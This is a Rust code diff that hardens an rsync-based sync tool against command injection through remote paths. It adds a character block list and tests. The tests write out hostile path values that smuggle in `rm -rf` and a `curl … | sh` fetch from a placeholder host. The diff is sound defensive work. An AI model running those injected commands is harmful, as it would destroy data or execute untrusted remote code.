@@ -205,7 +205,22 @@ pub enum SyncError {
         /// How many hosts the set matched.
         hosts: usize,
     },
-    /// `rsync` could not be started.
+    /// A remote path contains a character the remote shell would read as
+    /// syntax.
+    ///
+    /// `rsync` hands the remote path to a shell on the far side — that is how
+    /// `~` expands — so a path containing `;`, `$(…)` or a backtick is a
+    /// command on a machine the operator reached with an SSH key.
+    #[error("sync profile {name:?}: the remote path {path:?} contains {character:?}, which the remote shell would read as syntax rather than as part of a path")]
+    UnsafeRemotePath {
+        /// The profile.
+        name: String,
+        /// The path as written.
+        path: String,
+        /// The first character that made it unsafe.
+        character: char,
+    },
+    /// `rsync` itself could not be started.
     #[error("could not run rsync: {message}")]
     NotRunnable {
         /// The operating system's message.
@@ -384,6 +399,13 @@ impl SyncProfile {
     /// thrown away.
     fn checked_endpoint(&self, name: &str) -> Result<Endpoint, SyncError> {
         let endpoint = self.endpoint(name)?;
+        if let Some(character) = unsafe_remote_character(&endpoint.path) {
+            return Err(SyncError::UnsafeRemotePath {
+                name: name.to_owned(),
+                path: endpoint.path.clone(),
+                character,
+            });
+        }
         match self.direction {
             Direction::Push => {
                 if self.sources.is_empty() {
@@ -536,6 +558,46 @@ impl SyncProfile {
 /// `~otheruser` is left alone: resolving another account's home means reading
 /// the password database, and guessing `/home/<name>` is the kind of answer
 /// that is right until it is quietly wrong.
+/// The first character of a remote path that the remote shell would read as
+/// syntax, if there is one.
+///
+/// `rsync` hands a remote path to a shell on the far side: that is how `~`
+/// expands, and it is documented behaviour every profile in `04-cli-and-config`
+/// relies on. The same mechanism means a path containing `;`, `$(…)` or a
+/// backtick is a command, on a machine the operator reached with an SSH key.
+/// This module already defends against *option* injection with `--`, and
+/// `render` exists so that nothing spacedeck sends is ever assembled by a shell;
+/// the remote rsync path was the one place where a shell still assembled
+/// something.
+///
+/// The alternative, `rsync -s`, is what the manual recommends and it cannot be
+/// used here: `--protect-args` stops the remote shell expanding anything, `~`
+/// included, so it would break every `to = "@queues:~/ws"` in the documentation
+/// and in the operator's own configuration. Refusing the characters keeps `~`
+/// and keeps globs, which are the two expansions profiles actually use.
+fn unsafe_remote_character(path: &str) -> Option<char> {
+    path.chars().find(|c| {
+        matches!(
+            c,
+            ';' | '&'
+                | '|'
+                | '$'
+                | '`'
+                | '('
+                | ')'
+                | '<'
+                | '>'
+                | '{'
+                | '}'
+                | '\n'
+                | '\r'
+                | '"'
+                | '\''
+                | '\\'
+        )
+    })
+}
+
 fn expand_home(path: &str) -> String {
     let Some(home) = std::env::var_os("HOME") else {
         return path.to_owned();
@@ -1764,5 +1826,48 @@ to = "@queues:~/models"
         );
         // Named, so the reader knows which flag to reach for.
         assert!(error.to_string().contains("{host}"), "{error}");
+    }
+
+    #[test]
+    fn a_remote_path_that_would_run_a_command_is_refused() {
+        // rsync hands a remote path to a shell on the far side — that is how
+        // `~` expands — so a path is a command unless something says otherwise.
+        for path in [
+            "~/ws; rm -rf ~/data",
+            "~/ws/$(id)",
+            "~/ws/`id`",
+            "~/ws && curl http://example.invalid | sh",
+            "~/ws\nrm -rf /",
+        ] {
+            let profile: SyncProfile = toml::from_str(&format!(
+                "direction = \"push\"\nsources = [\"~/code\"]\nto = \"@work:{}\"\n",
+                path.replace('\n', "\\n")
+            ))
+            .unwrap();
+            assert!(
+                matches!(
+                    profile.transfer("p", "nova", "nova.example", true),
+                    Err(SyncError::UnsafeRemotePath { .. })
+                ),
+                "{path} was accepted"
+            );
+        }
+    }
+
+    #[test]
+    fn a_remote_path_keeps_the_expansions_profiles_actually_use() {
+        // `~` and globs stay: every documented profile uses the first, and
+        // refusing the second would be a behaviour change with no defence
+        // behind it. `-s`/`--protect-args` would have taken both away.
+        for path in ["~/ws", "~/ws/logs/*.json", "/scratch/data", "~/ws/run[1-5]"] {
+            let profile: SyncProfile = toml::from_str(&format!(
+                "direction = \"pull\"\nfrom = \"@work:{path}\"\ninto = \"~/fleet/{{host}}\"\n"
+            ))
+            .unwrap();
+            assert!(
+                profile.transfer("p", "nova", "nova.example", true).is_ok(),
+                "{path} was refused"
+            );
+        }
     }
 }
